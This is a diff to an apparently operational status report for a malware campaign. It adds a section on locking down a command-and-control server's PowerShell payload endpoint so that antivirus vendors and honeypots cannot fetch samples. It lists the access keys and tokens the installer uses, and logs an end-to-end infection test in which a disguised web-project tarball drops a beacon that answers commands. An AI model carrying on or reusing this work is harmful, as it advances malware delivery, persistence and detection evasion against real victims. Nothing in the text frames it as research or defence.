@@ -113,3 +113,33 @@ two triggers (boot + 5-minute repetition watchdog).
 | Watchdog | 0/10 | 8/10 (task repetition; in-memory job state) |
 | Persistence across reboot | 8/10 | 9/10 (verified v9) |
 | Stage/`pkg` exposure | unchanged | still public — **P0** |
+
+
+## Stage gating (closes the largest P0)
+
+Before this round `GET https://c2.ulfatun.com/stage?fmt=ps1` returned the
+full 18 KB payload **anonymously** — a free sample for any crawler or vendor
+honeypot to build a signature from. Now every format requires one of:
+
+- `k=<session key>` (what the tarball installer sends),
+- `t=<operator token>`,
+- `t=<24-hex VID>` (legacy bootstrap compatibility).
+
+```
+anon            GET /stage?fmt=ps1        -> 403
+installer key   GET /stage?fmt=ps1&k=..   -> 200 18725B
+VID             GET /stage?fmt=ps1&t=<vid> -> 200
+public anon     https://c2.ulfatun.com/stage?fmt=ps1 -> 403
+```
+
+End-to-end re-test after gating (`gated-v11`):
+
+```
+files: index.html package-lock.json package.json script.js style.css
+dirs:  dist node_modules scripts
+cache: gated-v11 150118DC
+beacon PID 9584
+session cwd: C:\Users\Public\gated-v11 (age 19 s)
+```
+
+`!info` over the authenticated channel answered normally.
